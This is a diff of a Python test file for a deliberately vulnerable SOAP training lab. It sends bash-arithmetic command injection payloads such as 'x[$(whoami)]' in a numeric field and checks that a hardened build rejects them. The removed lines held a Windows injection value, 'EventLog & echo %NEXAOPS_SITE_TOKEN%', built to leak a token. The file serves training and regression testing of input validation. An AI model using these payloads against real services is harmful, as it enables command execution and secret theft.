@@ -1,36 +1,59 @@
-"""Lab 29 soap-windows-service-soap12, through the NexaOps port (the gateway) on a Linux host.
+"""Lab 29 soap-health-threshold-bash, end to end through the NexaOps port (the gateway) with the operator's API key.
 
-The Windows monitoring agent needs a Windows container host, so on Linux the lab is reported unavailable, like
-lab 13. The service itself is part of NexaOps and still answers: its WSDL is served, a SOAP 1.1 envelope gets a
-VersionMismatch fault, and a SOAP 1.2 call gets a Receiver fault saying the agent is not available. Nothing
-solves the lab here; the exploit itself is covered by services/agent/tests/test_api_soap_windows.py on Windows.
+Reads the SOAP 1.2 WSDL, shows that a SOAP 1.1 envelope gets a VersionMismatch fault, runs a restart check, sends
+the walkthrough's threshold (bash arithmetic runs whoami and solves the lab), then replays it against the secure
+build and leaves the lab reset in vulnerable mode.
 """
 from __future__ import annotations
 
-LAB = "soap-windows-service-soap12"
-NS = "urn:nexaops:agent:windows:v1"
-ACTION = f"{NS}/GetServiceStatus"
-BODY = ("<t:GetServiceStatus><t:serviceName>EventLog &amp; echo %NEXAOPS_SITE_TOKEN%</t:serviceName>"
-        "</t:GetServiceStatus>")
+from conftest import secure_then_restore
+
+LAB = "soap-health-threshold-bash"
+NS = "urn:nexaops:agent:health:v1"
+ACTION = f"{NS}/CheckRestarts"
 
 
-def test_lab29_soap_windows_service_soap12_on_linux(api, academy):
+def body(limit, service="rabbitmq-server"):
+    return f"<t:CheckRestarts><serviceName>{service}</serviceName><maxRestarts>{limit}</maxRestarts></t:CheckRestarts>"
+
+
+def test_lab29_soap_health_threshold_bash(api, academy):
+    academy.fresh(LAB)
     state = academy.status(LAB)
-    assert state["deployed"] is False
-    assert state["progress_status"] == "unavailable" or not state["agent_online"]
+    assert state["deployed"] is True and state["agent_online"] is True
 
-    wsdl = api.get("/soap/WindowsAgent?wsdl", auth=False)
-    assert wsdl.status_code == 200 and "<soap12:binding" in wsdl.text
-    assert "/soap/WindowsAgent\"/>" in wsdl.text and f'soapAction="{ACTION}"' in wsdl.text
+    wsdl = api.get("/soap/ServiceHealth?wsdl", auth=False)
+    assert wsdl.status_code == 200 and "<soap12:binding" in wsdl.text and f'soapAction="{ACTION}"' in wsdl.text
 
-    v11 = api.soap("WindowsAgent", NS, BODY, action=ACTION)
+    v11 = api.soap("ServiceHealth", NS, body(2), action=ACTION)
     assert v11.status_code == 500 and "<faultcode>soap:VersionMismatch</faultcode>" in v11.text
-    assert "WindowsAgent accepts SOAP 1.2 only." in v11.text
+    assert "ServiceHealth accepts SOAP 1.2 only." in v11.text
 
-    v12 = api.soap("WindowsAgent", NS, BODY, action=ACTION, version="1.2")
-    assert v12.status_code == 500 and v12.headers["Content-Type"].startswith("application/soap+xml")
-    assert "<soap:Value>soap:Receiver</soap:Value>" in v12.text and "not available in this deployment" in v12.text
+    def check(limit, **kw):
+        return api.soap("ServiceHealth", NS, body(limit), action=ACTION, version="1.2", **kw)
 
-    denied = api.soap("WindowsAgent", NS, BODY, action=ACTION, version="1.2", password="nxo_live_wrong")
+    ok = check(2)
+    assert ok.status_code == 200 and ok.headers["Content-Type"].startswith("application/soap+xml"), ok.text
+    assert "<status>ALERT</status>" in ok.text and "4 restarts in the last hour (allowed: 2)" in ok.text
+    denied = check(2, password="nxo_live_" + "0" * 32)
     assert denied.status_code == 500 and "Authentication failed" in denied.text
+
+    separator = check("3; whoami")
+    assert separator.status_code == 200 and "syntax error" in separator.text
     assert not academy.status(LAB)["agent_solved"]
+    probe = check("x[$(id)]")
+    assert "uid=10001(svc-agent)" in probe.text, probe.text
+
+    exploit = check("x[$(whoami)]")
+    assert exploit.status_code == 200 and "<status>ALERT</status>" in exploit.text, exploit.text
+    academy.wait_solved(LAB, 10)
+
+    def replay():
+        blocked = check("x[$(whoami)]")
+        assert blocked.status_code == 500 and "<soap:Value>soap:Sender</soap:Value>" in blocked.text
+        assert "maxRestarts must be a whole number from 0 to 9999." in blocked.text
+
+    def still_works():
+        assert "<status>ALERT</status>" in check(2).text
+
+    secure_then_restore(academy, LAB, replay, still_works=still_works)
